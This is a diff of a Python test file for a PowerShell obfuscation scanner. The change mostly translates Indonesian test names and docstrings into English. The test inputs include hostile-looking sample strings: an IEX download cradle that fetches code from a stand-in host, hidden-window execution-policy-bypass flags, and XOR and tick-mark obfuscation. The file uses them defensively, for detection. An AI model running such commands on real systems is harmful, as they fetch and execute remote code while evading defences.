@@ -1,4 +1,4 @@
-"""Nol jaringan — test ps_obf_scan (pemindai penanda obfuscation PowerShell).
+"""Zero network — test ps_obf_scan (pemindai penanda obfuscation PowerShell).
 
 Semua sampel = string statis di memori; tool tidak pernah mengeksekusi
 skrip dan test tidak menyentuh jaringan.
@@ -34,9 +34,9 @@ Write-Output "selesai"
 
 
 class TestScanText(unittest.TestCase):
-    """Nol jaringan — taksonomi penanda pada string."""
+    """Zero network — taksonomi penanda pada string."""
 
-    def test_bersih_tanpa_penanda(self):
+    def test_clean_without_marker(self):
         fnds, dec = ps.scan_text(CLEAN)
         self.assertEqual(fnds, [])
         self.assertEqual(dec, [])
@@ -57,7 +57,7 @@ class TestScanText(unittest.TestCase):
         self.assertIn("hxxp", dec[0]["decoded"])
         self.assertIn("[.]", dec[0]["decoded"])
 
-    def test_encoded_command_rusak_tetap_ditemukan(self):
+    def test_broken_encoded_command_still_found(self):
         # payload cukup panjang tapi hasil dekodenya bukan teks plausibel:
         # temuan tetap ada, dekode gagal tercatat eksplisit (bukan crash,
         # bukan "bersih")
@@ -65,9 +65,9 @@ class TestScanText(unittest.TestCase):
         self.assertIn("encoded-command", checks(fnds))
         self.assertEqual(len(dec), 1)
         self.assertEqual(dec[0]["decoded"], "")
-        self.assertEqual(dec[0]["encoding"], "bukan-teks")
+        self.assertEqual(dec[0]["encoding"], "not-text")
 
-    def test_iex_dan_cradle(self):
+    def test_iex_and_cradle(self):
         fnds, _ = ps.scan_text(
             "iex (New-Object Net.WebClient).DownloadString("
             "'http://x.example/x')")  # noqa: S113 — sampel statis, tidak diakses
@@ -76,7 +76,7 @@ class TestScanText(unittest.TestCase):
         self.assertEqual(
             {f["severity"] for f in fnds}, {"high"})
 
-    def test_xor_kompresi_stealth(self):
+    def test_xor_compression_stealth(self):
         fnds, _ = ps.scan_text(
             "$d = $d -bxor 0x37; [IO.Compression.DeflateStream]::new($ms)")
         self.assertIn("xor-loop", checks(fnds))
@@ -84,7 +84,7 @@ class TestScanText(unittest.TestCase):
         f2, _ = ps.scan_text("powershell -w Hidden -nop -ep bypass -f a.ps1")
         self.assertIn("stealth-flags", checks(f2))
 
-    def test_tick_mark_dan_char_code(self):
+    def test_tick_mark_and_char_code(self):
         fnds, _ = ps.scan_text(
             "I`EX `n `s`t`r i`n`v`o`k`e; [char]0x68 + [char]0x69 + "
             "[char]0x20 + [char]0x21")
@@ -109,9 +109,9 @@ class TestScanText(unittest.TestCase):
 
 
 class TestFilesAndCLI(unittest.TestCase):
-    """Nol jaringan — pemindaian file + exit code."""
+    """Zero network — pemindaian file + exit code."""
 
-    def test_file_biner_fail_closed(self):
+    def test_binary_file_fail_closed(self):
         with tempfile.NamedTemporaryFile(suffix=".ps1", delete=False) as fh:
             fh.write(b"MZ\x00\x90\x00" + b"\x00" * 64)
             p = fh.name
@@ -168,7 +168,7 @@ class TestFilesAndCLI(unittest.TestCase):
                 capture_output=True, text=True, timeout=60)
             self.assertEqual(rh.returncode, 0)  # high gate: medium lolos
 
-    def test_dir_kosong_exit_2(self):
+    def test_empty_dir_exit_2(self):
         with tempfile.TemporaryDirectory() as td:
             r = subprocess.run(
                 [sys.executable, str(ROOT / "tools" / "ps_obf_scan.py"),
